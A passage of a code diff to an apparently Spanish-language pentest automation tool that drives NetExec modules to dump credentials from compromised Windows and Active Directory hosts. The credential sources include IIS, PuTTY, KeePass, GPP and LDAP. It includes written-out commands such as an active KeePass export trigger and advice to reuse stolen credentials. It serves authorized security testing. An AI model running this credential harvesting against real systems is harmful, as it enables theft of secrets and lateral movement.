     safe_out4 = _mask_out(out4, p)
     _step(res, shown_base + " -M iis", bool(iis_creds), safe_out4,
           note="Pwn3d! por SMB → credenciales en claro de los Application Pools de IIS (appcmd.exe), "
-               "si el equipo tiene IIS instalado")
+               "si el equipo tiene IIS instalado (ejecuta appcmd.exe vía PowerShell en el host)")
     for user, secret in iis_creds:
         if secret:
             _iis_f = (f"IIS: credencial en TEXTO CLARO de un Application Pool — «{user}:{secret}»   "
@@ -15502,8 +15658,10 @@ def _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool):
     # ── Lote 1 (OSCP-safe, SOLO LECTURA): "cofres de credenciales" tras Pwn3d! ──────
     # Batched en UNA sola llamada nxc ('-M a -M b -M c …') — comparte conexión SMB y
     # reduce el runtime a los 15 módulos en una ~sola cadena en vez de 15 llamadas.
-    # Cada módulo del lote hace SOLO LECTURA (registro, SYSVOL, DB de apps). Si falta
-    # el programa en el objetivo, nxc falla limpio por módulo; los demás siguen.
+    # La mayoría de módulos solo LEEN (registro, SYSVOL, ficheros), pero eventlog_creds
+    # (wevtutil), veeam y keepass_discover (PowerShell) EJECUTAN comandos en el host vía
+    # connection.execute, y winscp/putty cargan/descargan NTUSER.DAT en HKU del registro remoto
+    # (confirmado en el fuente). Si falta el programa en el objetivo, nxc falla limpio por módulo.
     _loot_mods = ("gpp_autologin", "reg-winlogon", "eventlog_creds", "powershell_history",
                   "veeam", "mremoteng", "rdcman", "winscp", "putty", "keepass_discover")
     rc5, out5, _ = _run_nxc_mods(res, base_cmd, _loot_mods, 240)
@@ -15515,7 +15673,9 @@ def _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool):
     _step(res, _loot_shown, False, safe_out5,   # 'False' provisional, se actualiza abajo
           note="Pwn3d! por SMB → batched: cofres de credenciales en SYSVOL/registro/aplicaciones "
                "(GPP autologon, Winlogon, event log, PowerShell history, Veeam, mRemoteNG, RDCMan, "
-               "WinSCP, PuTTY, KeePass) — SOLO LECTURA por módulo; si falta en el objetivo, falla limpio")
+               "WinSCP, PuTTY, KeePass) — NO es solo lectura: eventlog_creds (wevtutil), veeam y keepass_discover "
+               "(PowerShell) EJECUTAN comandos en el host, y winscp/putty cargan NTUSER.DAT de cada usuario en "
+               "HKU del registro remoto; el resto lee SYSVOL/registro/ficheros. Si falta en el objetivo, falla limpio")
     # gpp_autologin
     gpp_a = _parse_gpp_autologin(per5["gpp_autologin"])
     if gpp_a["usernames"] and gpp_a["passwords"]:
@@ -15598,6 +15758,11 @@ def _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool):
             _pool_add(pool, user, pw, False)
     # putty
     psess = _parse_putty_sessions(per5["putty"])
+    for _pp_sess, _pp_host, _pp_user, _pp_pw in _parse_putty_proxy(per5["putty"]):
+        _loot_hit = True
+        res["findings"].append(("alta",
+            f"PuTTY: credenciales de PROXY guardadas en la sesión '{_pp_sess}' — «{_pp_user}:{_pp_pw}» "
+            f"(proxy {_pp_host}) — no es una clave SSH: reutilízalas contra ese proxy/servicios internos"))
     if psess:
         _loot_hit = True
         _pu_name, _pu_host = psess[0][0], psess[0][1]
@@ -15631,8 +15796,8 @@ def _dump_creds_batch1(res, base_cmd, shown_base, ip, p, pool):
                    "palantir no lo encadena solo")
         res["findings"].append(("critica", _kp_txt))
         _attach_cmd(res, _kp_txt, [
-            shown_base + " -M keepass_trigger -o KEEPASS_PATH=<ruta_KeePass.config.xml>   "
-            "# paso MANUAL (ACTIVO, muta config). Por defecto exporta a C:\\Users\\Public\\export.xml; "
+            shown_base + " -M keepass_trigger -o KEEPASS_CONFIG_PATH=<ruta_KeePass.config.xml>   "
+            "# paso MANUAL (ACTIVO, muta config); añade ACTION=ADD|CHECK|RESTART|POLL|CLEAN|ALL (obligatoria). Por defecto exporta a C:\\Users\\Public\\export.xml; "
             "revisa 'nxc smb <ip> -u U -p P -M keepass_trigger -o ACTION=CLEAN' para deshacer"])
     # Resumen del paso (actualiza el _step de arriba sin volverlo a añadir)
     res["steps"][-1]["ok"] = _loot_hit
@@ -15653,7 +15818,8 @@ def _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash):
     _step(res, _det_shown, False, safe_out6,
           note="Pwn3d! por SMB → batched: detección de postura (RunAsPPL/BitLocker/UAC/"
                "AlwaysInstallElevated/NTLMv1/Spooler/PrintNightmare/CVE-2019-1040/CVEs por build/"
-               "AV/MSOL) — SOLO LECTURA por módulo")
+               "AV/MSOL) — bitlocker y msol EJECUTAN PowerShell en el host y printnightmare lanza una llamada RPC "
+               "RpcAddPrinterDriverEx de sondeo; el resto solo lee registro/estado")
     # runasppl: enabled ⇒ lsassy puede fallar limpio → sugerir nanodump/handlekatz/procdump (MANUAL)
     ppl = _parse_runasppl(per6["runasppl"])
     if ppl is True:
@@ -15968,6 +16134,17 @@ def _parse_daclread_rights(out):
     return found
 
 
+_DACLREAD_UNRESOLVED_RE = re.compile(r"(?:Principal|Target) SID not found in LDAP \([^)]*\)")
+
+
+def _daclread_unresolved(out):
+    """Mensajes con que `nxc -M daclread` dice que NO pudo resolver el principal o el objeto
+    (log.fail 'Principal SID not found in LDAP (X)' / 'Target SID not found in LDAP (Y)' en
+    nxc/modules/daclread.py): entonces no leyó ninguna DACL, y un resultado sin ACEs no significa
+    'sin derechos' (pasa con un AD no inglés —nombres fijos de grupo— o con 'user@dominio'). Puro."""
+    return list(dict.fromkeys(_DACLREAD_UNRESOLVED_RE.findall(out or "")))
+
+
 def _daclread_has_ace(out):
     """¿`nxc -M daclread` imprimió alguna ACE? (con RIGHTS=DCSync y PRINCIPAL filtrados, una sola
     ACE ya significa que el principal tiene el derecho buscado). Puro → testeable sin red."""
@@ -16079,8 +16256,14 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
     ruta del assessment) y palantir no tenía forma de verlo solo — había que tirar de BloodHound
     a mano."""
     def _dacl(opts):
-        return _run_capture_retry([nxc, "ldap", ip] + auth_args + ["-M", "daclread", "-o"] + opts,
-                                  timeout=90, quiet=True)
+        rc_, out_ = _run_capture_retry([nxc, "ldap", ip] + auth_args + ["-M", "daclread", "-o"] + opts,
+                                       timeout=90, quiet=True)
+        for _msg in _daclread_unresolved(out_):
+            _add_once(res, "info",
+                      f"AD (cred {u}): daclread NO se pudo comprobar — «{_msg}»: no leyó la DACL, así que "
+                      "«sin derechos» sería un falso negativo (AD no inglés o usuario mal escrito: revisa con BloodHound/bloodyAD)",
+                      f"daclread sin resolver {_msg}", seen)
+        return rc_, out_
 
     def _m(o):   # enmascara el secreto en la salida guardada (igual que mask() de _creds_enum)
         return o if is_hash else _mask_out(o, secret)
@@ -16569,6 +16752,15 @@ def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, doma
                 _attach_cmd(res, _sysvol_f, [
                     f"{nxc} smb {ip} {shown_auth} -M {mod} | grep -iE 'username|password|Found'"
                     "   # lee la credencial YA descifrada de SYSVOL (clave AES pública MS14-025) y reutilízala en otros servicios"])
+        # gpp_privileges (módulo SMB, on_login): lista los privilegios que asignan los GPO
+        # (GptTmpl.inf de SYSVOL, '[Privilege Rights]') con los SIDs resueltos. SOLO LECTURA.
+        # Formato real (nxc/modules/gpp_privileges.py): '[+] Privileges extracted from <ruta>:'
+        # y por privilegio highlight '<Privilegio>: <trustee1>, <trustee2>'.
+        rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["-M", "gpp_privileges"], timeout=120, quiet=True)
+        _gp_hit = _gpp_priv_findings(res, u, _nxc_split_by_module(out or "", ("gpp_privileges",))["gpp_privileges"], seen)
+        _step(res, f"{nxc} smb {ip} {shown_auth} -M gpp_privileges", _gp_hit, mask(out),
+              note="GPO: privilegios de usuario asignados por GptTmpl.inf en SYSVOL (SeDebug, SeBackup…), "
+                   "SIDs resueltos — SOLO LECTURA de SYSVOL")
         # noPac / "Sam the Admin" (CVE-2021-42278 + CVE-2021-42287): con CUALQUIER cuenta
         # de dominio válida (no hace falta admin) nxc pide un TGT con y sin PAC y compara
         # tamaños — si el DC no valida bien el nombre de la máquina (machineAccountQuota
@@ -17360,12 +17552,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # regex genérico que el spider de contenido (_SPIDER_SECRET_REGEX) sobre el output
     # crudo, por la misma razón que en fp_ldap: no hay formato de salida documentado.
     rc, out = _run_capture_retry([nxc, "ldap", ip] + A() + ["-M", "get-desc-users"], timeout=90, quiet=True)
-    # Fuera las líneas de estado de nxc ('[+] dom\\user:CONTRASEÑA', '[*] …'): el login imprime la
-    # contraseña en claro y el nombre del host/dominio/usuario puede contener 'cred'/'secret'/'pwd'
-    # → falso positivo (auditoría C4).
-    _desc_body = "\n".join(l for l in (out or "").splitlines()
-                           if not re.match(r"^(?:\S+\s+\S+\s+\d+\s+\S+\s+)?\[[-+*!]\]", l.strip()))
-    desc_hit = bool(re.search(_SPIDER_SECRET_REGEX, _desc_body, re.I))
+    desc_hit = bool(_desc_users_hits(out))
     _step(res, f"{nxc} ldap {ip} {shown_auth} -M get-desc-users", desc_hit, mask(out),
           note="busca contraseñas en el campo 'description' de las cuentas de usuario (fallo de higiene clásico en AD)")
     if desc_hit:
@@ -17379,17 +17566,19 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # Batched igual que los lotes SMB. Módulos: dump-computers (FQDN+OS de TODOS los
     # equipos), get-info-users ('info' puede contener contraseñas), get-userPassword /
     # get-unixUserPassword (atributos con contraseña en claro cuando están mal usados),
-    # subnets (sitios/subnets AD), gpp_privileges (privilegios asignados por GPO con
-    # SIDs resueltos). Solo LECTURA — cada módulo cae limpio si el atributo no existe.
+    # subnets (sitios/subnets AD). Solo LECTURA — cada módulo cae limpio si el atributo no
+    # existe. gpp_privileges NO va aquí: el módulo declara supported_protocols = ["smb"] y nxc
+    # aborta el comando ENTERO ('Module GPP_PRIVILEGES is not supported for protocol ldap') antes
+    # de conectar; se lanza por SMB en _creds_enum_smb, junto a gpp_password/gpp_autologin.
     if is_dc:
         _ldap_mods = ("dump-computers", "get-info-users", "get-userPassword",
-                      "get-unixUserPassword", "subnets", "gpp_privileges")
+                      "get-unixUserPassword", "subnets")
         rc, _lout, _ = _run_nxc_mods(res, [nxc, "ldap", ip] + A(), _ldap_mods, 180, runner=_run_capture_retry)
         _lshown = f"{nxc} ldap {ip} {shown_auth} " + " ".join(f"-M {m}" for m in _ldap_mods)
         _lper = _nxc_split_by_module(_lout or "", _ldap_mods)
         _lhit = False
         _step(res, _lshown, False, mask(_lout),
-              note=f"LDAP (cred {u}) batched: computers/info/userPassword/unixUserPassword/subnets/gpp_privileges — SOLO LECTURA")
+              note=f"LDAP (cred {u}) batched: computers/info/userPassword/unixUserPassword/subnets — SOLO LECTURA")
         # dump-computers
         comps = _parse_dump_computers(_lper["dump-computers"])
         if comps:
@@ -17434,19 +17623,6 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                       + (f" / {len(snets)} subnet(s): " + ", ".join(snets[:5]) if snets else "")
                       + (" …" if len(snets) > 5 else ""),
                       "ad_sites_subnets", seen)
-        # gpp_privileges
-        gp_privs = _parse_gpp_privileges(_lper["gpp_privileges"])
-        _dangerous_privs = {"SeImpersonatePrivilege", "SeAssignPrimaryTokenPrivilege",
-                            "SeBackupPrivilege", "SeRestorePrivilege", "SeDebugPrivilege",
-                            "SeLoadDriverPrivilege", "SeTcbPrivilege",
-                            "SeTakeOwnershipPrivilege", "SeCreateTokenPrivilege"}
-        for priv, trustees in gp_privs:
-            _lhit = True
-            sev = "alta" if priv in _dangerous_privs else "info"
-            _add_once(res, sev,
-                      f"LDAP (cred {u}): GPO asigna '{priv}' a {', '.join(trustees[:5])}"
-                      + (" …" if len(trustees) > 5 else ""),
-                      f"gpp_priv {priv}", seen)
         res["steps"][-1]["ok"] = _lhit
     # LAPS: ¿puede ESTA credencial leer la contraseña de administrador local que LAPS
     # rota automáticamente (atributo ms-Mcs-AdmPwd / msLAPS-Password)? Por diseño solo
